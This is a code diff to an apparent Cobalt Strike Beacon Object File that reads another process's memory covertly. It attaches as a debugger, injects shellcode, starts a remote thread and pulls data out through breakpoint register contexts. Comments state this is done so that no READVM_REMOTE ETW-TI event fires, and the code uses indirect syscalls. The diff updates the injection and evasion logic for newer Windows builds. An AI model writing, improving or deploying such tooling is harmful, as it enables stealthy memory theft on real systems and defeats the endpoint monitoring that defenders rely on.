@@ -112,6 +112,8 @@ typedef LONG NTSTATUS;
 #define DE_PROCESS_VM_WRITE             0x0020u
 #define DE_PROCESS_VM_READ              0x0010u
 #define DE_THREAD_ALL_ACCESS            0x001FFFFFu
+/* Minimal thread rights for the reader: query + get context + terminate */
+#define DE_THREAD_READER_ACCESS         (DE_THREAD_GET_CONTEXT | DE_THREAD_SUSPEND_RESUME | 0x0001u /* TERMINATE */)
 #define DE_THREAD_SUSPEND_RESUME        0x0002u
 #define DE_THREAD_GET_CONTEXT           0x0008u
 #define DE_SECTION_ALL_ACCESS           0x000F001Fu
@@ -627,7 +629,6 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
     LARGE_INTEGER timeout;
 
     int          initial_bp_seen = 0;
-    int          sc_thread_seen  = 0;
 
     /* ---- Open target process ---- */
     bof_zero((volatile BYTE *)&oa, sizeof(oa));
@@ -675,12 +676,19 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
 
     for (;;) {
         bof_zero((volatile BYTE *)&wsc, sizeof(wsc));
-        st = ISYSCALL3(&sc_dbg_wait, hDbg, &wsc, &timeout);
+        st = ISYSCALL4(&sc_dbg_wait, hDbg, (ULONG_PTR)0, &timeout, &wsc);
         if (!NT_SUCCESS(st)) {
             if (st == DE_STATUS_PENDING) break;
             BeaconPrintf(CALLBACK_ERROR, EFMT("e4", "drain 0x%08x"), (unsigned)st);
             goto cleanup;
         }
+
+        /* DbgIdle: no more pending events.  On Build 29728+ the kernel
+         * may deliver idle instead of the initial breakpoint.  No valid
+         * CLIENT_ID accompanies this state so NtDebugContinue must not
+         * be called. */
+        if (wsc.NewState == DE_DbgIdle)
+            break;
 
         /* Close file handles from LOAD_DLL and CREATE_PROCESS events
          * to prevent handle leaks. */
@@ -793,7 +801,7 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
     /* ---- Create remote thread at shellcode address ---- */
     st = ISYSCALL11(&sc_create_thread,
         &hThread,
-        (ULONG_PTR)DE_THREAD_ALL_ACCESS,
+        (ULONG_PTR)DE_THREAD_READER_ACCESS,
         (ULONG_PTR)0,                      /* ObjectAttributes */
         hProc,
         remote_map,                         /* StartRoutine = shellcode */
@@ -820,7 +828,7 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
 
         for (;;) {
             bof_zero((volatile BYTE *)&wsc, sizeof(wsc));
-            st = ISYSCALL3(&sc_dbg_wait, hDbg, &wsc, &timeout);
+            st = ISYSCALL4(&sc_dbg_wait, hDbg, (ULONG_PTR)0, &timeout, &wsc);
 
             if (!NT_SUCCESS(st)) {
                 BeaconPrintf(CALLBACK_ERROR,
@@ -828,6 +836,11 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
                     (unsigned)st, (unsigned)chunk_idx);
                 goto cleanup_thread;
             }
+
+            /* DbgIdle: no pending event.  Skip NtDebugContinue
+             * (no valid CLIENT_ID) and retry the wait. */
+            if (wsc.NewState == DE_DbgIdle)
+                continue;
 
             /* Handle debug events from our reader thread or others. */
             if (wsc.NewState == DE_DbgExceptionStateChange ||
@@ -837,53 +850,28 @@ static int do_read(DWORD target_pid, DWORD64 src_addr, DWORD byte_count)
                     wsc.StateInfo.Exception.ExceptionRecord.ExceptionCode;
 
                 if (exc_code == DE_STATUS_BREAKPOINT) {
-                    /* This is our data delivery INT3.
-                     * The CONTEXT is not directly in DBGUI_WAIT_STATE_CHANGE
-                     * on modern Windows.  We need to use NtGetContextThread
-                     * on the excepting thread to retrieve the full CONTEXT
-                     * including XMM registers.  However, this call goes
-                     * through the debug port path and does NOT fire
-                     * READVM_REMOTE, only the debug CONTEXT delivery path.
-                     *
-                     * Actually, the debug event DOES contain the CONTEXT
-                     * through the debug port message.  But the user-mode
-                     * API surfaces it via NtGetContextThread on the
-                     * suspended debug thread.  Since the thread is
-                     * suspended by the debug event, GetThreadContext
-                     * reads from KTRAP_FRAME, not MmCopyVirtualMemory.
-                     *
-                     * We need the thread handle from the CREATE_THREAD
-                     * debug event.  For simplicity, we use our hThread
-                     * handle which has THREAD_ALL_ACCESS. */
-
-                    /* For the first exception from our shellcode thread,
-                     * skip if it's the thread creation breakpoint. */
-                    if (!sc_thread_seen) {
-                        sc_thread_seen = 1;
-                        st = ISYSCALL3(&sc_dbg_continue,
-                            hDbg, &wsc.AppClientId,
-                            (ULONG_PTR)DE_DBG_CONTINUE);
-                        continue;
+                    /* Verify this INT3 is from our reader shellcode.
+                     * Initial breakpoints (process-attach, thread-start)
+                     * fire from ntdll!DbgBreakPoint, outside the shared
+                     * section mapping.  On Build 29728+ the kernel may
+                     * not deliver initial breakpoints at all, so we
+                     * identify our data by address instead of counting. */
+                    {
+                        PVOID ea = wsc.StateInfo.Exception.ExceptionRecord.ExceptionAddress;
+                        if ((ULONG_PTR)ea < (ULONG_PTR)remote_map ||
+                            (ULONG_PTR)ea >= (ULONG_PTR)remote_map + SECTION_SIZE) {
+                            st = ISYSCALL3(&sc_dbg_continue,
+                                hDbg, &wsc.AppClientId,
+                                (ULONG_PTR)DE_DBG_CONTINUE);
+                            if (!NT_SUCCESS(st)) goto cleanup_thread;
+                            continue;
+                        }
                     }
 
-                    /* Extract register data from the CONTEXT.
-                     * We use BeaconGetThreadContext which calls
-                     * NtGetContextThread under the hood.  But we're
-                     * in a BOF and want to avoid DFR.  Instead, we
-                     * directly read the exception record and use the
-                     * debug port path.
-                     *
-                     * On Windows, when a debugged thread hits INT3,
-                     * the kernel suspends it and delivers the event.
-                     * The CONTEXT (including all registers) is
-                     * accessible via NtGetContextThread on the
-                     * suspended thread.  This path reads from the
-                     * KTRAP_FRAME, not from process VM. */
-
-                    /* Use NtGetContextThread via indirect syscall.
-                     * The thread is suspended by the debug event, so
-                     * the kernel reads from KTRAP_FRAME, not from
-                     * process virtual memory. */
+                    /* Data delivery INT3 from our shellcode.
+                     * NtGetContextThread on the debug-suspended thread
+                     * reads from KTRAP_FRAME, not MmCopyVirtualMemory,
+                     * so no READVM_REMOTE ETW-TI event fires. */
                     {
                         DE_CONTEXT dc;
                         NTSTATUS gst;
@@ -949,8 +937,9 @@ cleanup_thread:
             LARGE_INTEGER short_to;
             short_to.QuadPart = -10000000LL; /* 1 second */
             bof_zero((volatile BYTE *)&wsc, sizeof(wsc));
-            st = ISYSCALL3(&sc_dbg_wait, hDbg, &wsc, &short_to);
+            st = ISYSCALL4(&sc_dbg_wait, hDbg, (ULONG_PTR)0, &short_to, &wsc);
             if (!NT_SUCCESS(st)) break;
+            if (wsc.NewState == DE_DbgIdle) break;
 
             if (wsc.NewState == DE_DbgLoadDllStateChange) {
                 if (wsc.StateInfo.LoadDll.FileHandle)
